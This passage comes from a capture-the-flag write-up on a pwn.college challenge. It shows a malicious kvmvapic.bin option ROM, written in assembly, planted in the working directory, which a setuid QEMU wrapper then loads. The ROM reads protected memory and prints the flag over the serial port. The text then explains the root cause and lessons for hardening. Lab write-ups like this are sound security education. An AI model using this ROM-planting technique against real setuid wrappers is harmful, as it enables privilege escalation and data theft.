+no directory at all.</p><p>Drop it in the cwd directly instead:</p><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt>1
+</span><span class=lnt>2
+</span><span class=lnt>3
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-fallback data-lang=fallback><span class=line><span class=cl>$ cp rom.bin kvmvapic.bin
+</span></span><span class=line><span class=cl>(qemu) info roms
+</span></span><span class=line><span class=cl>fw=genroms/kvmvapic.bin size=0x000800 name=&#34;kvmvapic.bin&#34;
+</span></span></code></pre></td></tr></table></div></div><p><code>0x800</code>. That&rsquo;s mine. QEMU loaded my file out of the directory I happened to be standing in, and
+the BIOS is going to execute it.</p><hr><h2 id=the-rom-0x55-0xaa-size-in-blocks-entry-at-offset-3-checksum-zero>The ROM: 0x55 0xAA, size in blocks, entry at offset 3, checksum zero<a hidden class=anchor aria-hidden=true href=#the-rom-0x55-0xaa-size-in-blocks-entry-at-offset-3-checksum-zero>#</a></h2><p>An option ROM needs a <code>0x55 0xAA</code> signature, its size in 512-byte blocks at offset 2, an entry
+point at offset 3 that the BIOS far-calls, and all its bytes summing to zero mod 256.</p><p>The only real subtlety is <strong>A20</strong>. At boot the A20 gate is off, so address line 20 is forced low
+and <code>0xFFFF:0x0010</code>, which should be linear <code>0x100000</code>, wraps around to <code>0x000000</code> and you read
+the interrupt vector table instead of the flag. One <code>out</code> to port 0x92 fixes it:</p><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt> 1
+</span><span class=lnt> 2
+</span><span class=lnt> 3
+</span><span class=lnt> 4
+</span><span class=lnt> 5
+</span><span class=lnt> 6
+</span><span class=lnt> 7
+</span><span class=lnt> 8
+</span><span class=lnt> 9
+</span><span class=lnt>10
+</span><span class=lnt>11
+</span><span class=lnt>12
+</span><span class=lnt>13
+</span><span class=lnt>14
+</span><span class=lnt>15
+</span><span class=lnt>16
+</span><span class=lnt>17
+</span><span class=lnt>18
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-asm data-lang=asm><span class=line><span class=cl>    <span class=nf>db</span> <span class=mi>0x55</span><span class=p>,</span> <span class=mi>0xAA</span>          <span class=c1>; option ROM signature
+</span></span></span><span class=line><span class=cl>    <span class=nf>db</span> <span class=mi>4</span>                   <span class=c1>; length in 512-byte blocks
+</span></span></span><span class=line><span class=cl>    <span class=nf>jmp</span> <span class=no>short</span> <span class=no>start</span>        <span class=c1>; BIOS far-calls offset 3
+</span></span></span><span class=line><span class=cl>    <span class=nf>nop</span>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl><span class=nl>start:</span>
+</span></span><span class=line><span class=cl>    <span class=nf>pusha</span>
+</span></span><span class=line><span class=cl>    <span class=nf>push</span> <span class=no>ds</span>
+</span></span><span class=line><span class=cl>    <span class=nf>push</span> <span class=no>es</span>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl>    <span class=nf>in</span>  <span class=no>al</span><span class=p>,</span> <span class=mi>0x92</span>           <span class=c1>; fast A20 gate, or 0xFFFF:0x0010 wraps to 0
+</span></span></span><span class=line><span class=cl>    <span class=nf>or</span>  <span class=no>al</span><span class=p>,</span> <span class=mi>2</span>
+</span></span><span class=line><span class=cl>    <span class=nf>out</span> <span class=mi>0x92</span><span class=p>,</span> <span class=no>al</span>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl>    <span class=nf>mov</span> <span class=no>ax</span><span class=p>,</span> <span class=mi>0xFFFF</span>
+</span></span><span class=line><span class=cl>    <span class=nf>mov</span> <span class=no>es</span><span class=p>,</span> <span class=no>ax</span>
+</span></span><span class=line><span class=cl>    <span class=nf>mov</span> <span class=no>si</span><span class=p>,</span> <span class=mi>0x0010</span>         <span class=c1>; es:si -&gt; 0xFFFF0 + 0x10 = 0x100000
+</span></span></span><span class=line><span class=cl>    <span class=nf>mov</span> <span class=no>cx</span><span class=p>,</span> <span class=mi>80</span>
+</span></span></code></pre></td></tr></table></div></div><p>Then just walk it out to COM1, polling the line-status register so nothing gets dropped:</p><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt> 1
+</span><span class=lnt> 2
+</span><span class=lnt> 3
+</span><span class=lnt> 4
+</span><span class=lnt> 5
+</span><span class=lnt> 6
+</span><span class=lnt> 7
+</span><span class=lnt> 8
+</span><span class=lnt> 9
+</span><span class=lnt>10
+</span><span class=lnt>11
+</span><span class=lnt>12
+</span><span class=lnt>13
+</span><span class=lnt>14
+</span><span class=lnt>15
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-asm data-lang=asm><span class=line><span class=cl><span class=nl>putc:</span>
+</span></span><span class=line><span class=cl>    <span class=nf>push</span> <span class=no>ax</span>
+</span></span><span class=line><span class=cl>    <span class=nf>push</span> <span class=no>dx</span>
+</span></span><span class=line><span class=cl>    <span class=nf>mov</span> <span class=no>ah</span><span class=p>,</span> <span class=no>al</span>
+</span></span><span class=line><span class=cl>    <span class=nf>mov</span> <span class=no>dx</span><span class=p>,</span> <span class=mi>0x3FD</span>
+</span></span><span class=line><span class=cl><span class=nl>.wait:</span>
+</span></span><span class=line><span class=cl>    <span class=nf>in</span>  <span class=no>al</span><span class=p>,</span> <span class=no>dx</span>
+</span></span><span class=line><span class=cl>    <span class=nf>test</span> <span class=no>al</span><span class=p>,</span> <span class=mi>0x20</span>
+</span></span><span class=line><span class=cl>    <span class=nf>jz</span>  <span class=no>.wait</span>
+</span></span><span class=line><span class=cl>    <span class=nf>mov</span> <span class=no>dx</span><span class=p>,</span> <span class=mi>0x3F8</span>
+</span></span><span class=line><span class=cl>    <span class=nf>mov</span> <span class=no>al</span><span class=p>,</span> <span class=no>ah</span>
+</span></span><span class=line><span class=cl>    <span class=nf>out</span> <span class=no>dx</span><span class=p>,</span> <span class=no>al</span>
+</span></span><span class=line><span class=cl>    <span class=nf>pop</span> <span class=no>dx</span>
+</span></span><span class=line><span class=cl>    <span class=nf>pop</span> <span class=no>ax</span>
+</span></span><span class=line><span class=cl>    <span class=nf>ret</span>
+</span></span></code></pre></td></tr></table></div></div><p>I went to the UART directly rather than <code>int 0x14</code> because I didn&rsquo;t want to depend on how far
+along the BIOS was when my ROM gets called. It also <code>retf</code>s cleanly at the end, so the tree still
+boots afterwards, which is a nice touch when you want to prove you didn&rsquo;t just break the machine.</p><p>Build it, fix the header, stand in the right directory, go:</p><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt> 1
+</span><span class=lnt> 2
+</span><span class=lnt> 3
+</span><span class=lnt> 4
+</span><span class=lnt> 5
+</span><span class=lnt> 6
+</span><span class=lnt> 7
+</span><span class=lnt> 8
+</span><span class=lnt> 9
+</span><span class=lnt>10
+</span><span class=lnt>11
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-fallback data-lang=fallback><span class=line><span class=cl>$ cd ~/w2 &amp;&amp; ls
+</span></span><span class=line><span class=cl>kvmvapic.bin
+</span></span><span class=line><span class=cl>$ /challenge/boot
+</span></span><span class=line><span class=cl>pwn.college{...}
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl>      *
+</span></span><span class=line><span class=cl>     /_\
+</span></span><span class=line><span class=cl>    /   \
+</span></span><span class=line><span class=cl>   /_____\
+</span></span><span class=line><span class=cl>      |
+</span></span><span class=line><span class=cl>Merry Christmas!
+</span></span></code></pre></td></tr></table></div></div><p>Flag first, then the tree lights up as normal.</p><hr><h2 id=root-cause-the-bug-was-in-the-plumbing-not-the-thing-i-was-pointed-at>Root cause: the bug was in the plumbing, not the thing I was pointed at<a hidden class=anchor aria-hidden=true href=#root-cause-the-bug-was-in-the-plumbing-not-the-thing-i-was-pointed-at>#</a></h2><p>The bug isn&rsquo;t in the thing you&rsquo;re pointed at. The floppy is a complete, correct little program
+and I burned real time proving it. Everything interesting happens in the plumbing that nobody
+wrote down: a ROM QEMU adds on its own, loaded by a path lookup that prefers your working
+directory.</p><p>Two patterns worth keeping:</p><p><strong>Setuid plus relative paths is the whole bug.</strong> <code>/challenge/boot</code> is careful about its
+arguments: no <code>"$@"</code>, <code>-no-user-config</code>, monitor and network off. But it never changes directory,
+and QEMU resolves a firmware name against the cwd before the system paths. Every hardening
+decision on that command line is undone by one inherited environment value. If you&rsquo;re writing a
+setuid wrapper, the cwd is attacker-controlled input just like <code>argv</code> and the environment.</p><p><strong>Read what the emulator adds for you, not just what you asked for.</strong> <code>-nodefaults</code> and
+<code>-nic none</code> make it feel like a bare machine. It isn&rsquo;t: <code>info roms</code> lists firmware you never
+requested, and any of it that gets executed is attack surface. Tracing with <code>-d in_asm</code> and
+diffing executed addresses against &ldquo;where do I think code lives&rdquo; found it in about a minute,
+after I&rsquo;d spent much longer staring at a 512-byte boot sector that was fine.</p><p>And the hint was accurate, which is the fun part: <em>&ldquo;before the floppy even clicked, the machine
+tried to access some strange instructions no elf remembered leaving on the workbench&rdquo;</em> is a
+precise description of the option ROM scan. <em>&ldquo;Has it really always done that?&rdquo;</em> Yes. It always
+has.</p><hr><h2 id=files>Files<a hidden class=anchor aria-hidden=true href=#files>#</a></h2><table><thead><tr><th>path</th><th>what</th></tr></thead><tbody><tr><td><code>rom.asm</code></td><td>the option ROM: A20 on, read 0xFFFF:0x0010, dump to COM1, return</td></tr><tr><td><code>build.sh</code></td><td>assembles it and fixes the size byte and checksum</td></tr><tr><td><code>src/boot.sh</code></td><td><code>/challenge/boot</code>, the setuid QEMU wrapper</td></tr><tr><td><code>src/boot.img</code></td><td>the 512-byte Christmas-tree bootloader (a dead end, but a tidy one)</td></tr></tbody></table><p>To reproduce: <code>./build.sh</code>, then <code>cd</code> into a directory containing the resulting <code>kvmvapic.bin</code>
+and run <code>/challenge/boot</code>.</p></div><footer class=post-footer><ul class=post-tags><li><a href=https://cyfun.dev/tags/ctf/>Ctf</a></li><li><a href=https://cyfun.dev/tags/pwn.college/>Pwn.college</a></li><li><a href=https://cyfun.dev/tags/advent-of-pwn/>Advent-of-Pwn</a></li><li><a href=https://cyfun.dev/tags/writeup/>Writeup</a></li><li><a href=https://cyfun.dev/tags/qemu/>Qemu</a></li><li><a href=https://cyfun.dev/tags/option-rom/>Option-Rom</a></li><li><a href=https://cyfun.dev/tags/bios/>Bios</a></li><li><a href=https://cyfun.dev/tags/setuid/>Setuid</a></li><li><a href=https://cyfun.dev/tags/real-mode/>Real-Mode</a></li></ul></footer></article></main><footer class="footer site-footer"><span>&copy; 2026 <a href=https://cyfun.dev/>CyFun</a></span>
+<span>built with <a href=https://gohugo.io/ rel="noopener noreferrer" target=_blank>Hugo</a> and <a href=https://github.com/adityatelange/hugo-PaperMod/ rel=noopener target=_blank>PaperMod</a></span></footer><a href=#top aria-label="go to top" title="Go to Top (Alt + G)" class=top-link id=top-link accesskey=g><svg viewBox="0 0 12 6" fill="currentColor"><path d="M12 6H0l6-6z"/></svg>
+</a><script>let menu=document.getElementById("menu");menu&&(menu.scrollLeft=localStorage.getItem("menu-scroll-position"),menu.onscroll=function(){localStorage.setItem("menu-scroll-position",menu.scrollLeft)}),document.querySelectorAll('a[href^="#"]').forEach(e=>{e.addEventListener("click",function(e){e.preventDefault();var t=this.getAttribute("href").substr(1);window.matchMedia("(prefers-reduced-motion: reduce)").matches?document.querySelector(`[id='${decodeURIComponent(t)}']`).scrollIntoView():document.querySelector(`[id='${decodeURIComponent(t)}']`).scrollIntoView({behavior:"smooth"}),t==="top"?history.replaceState(null,null," "):history.pushState(null,null,`#${t}`)})})</script><script>var mybutton=document.getElementById("top-link");window.onscroll=function(){document.body.scrollTop>800||document.documentElement.scrollTop>800?(mybutton.style.visibility="visible",mybutton.style.opacity="1"):(mybutton.style.visibility="hidden",mybutton.style.opacity="0")}</script><script>document.getElementById("theme-toggle").addEventListener("click",()=>{document.body.className.includes("dark")?(document.body.classList.remove("dark"),localStorage.setItem("pref-theme","light")):(document.body.classList.add("dark"),localStorage.setItem("pref-theme","dark"))})</script></body></html>
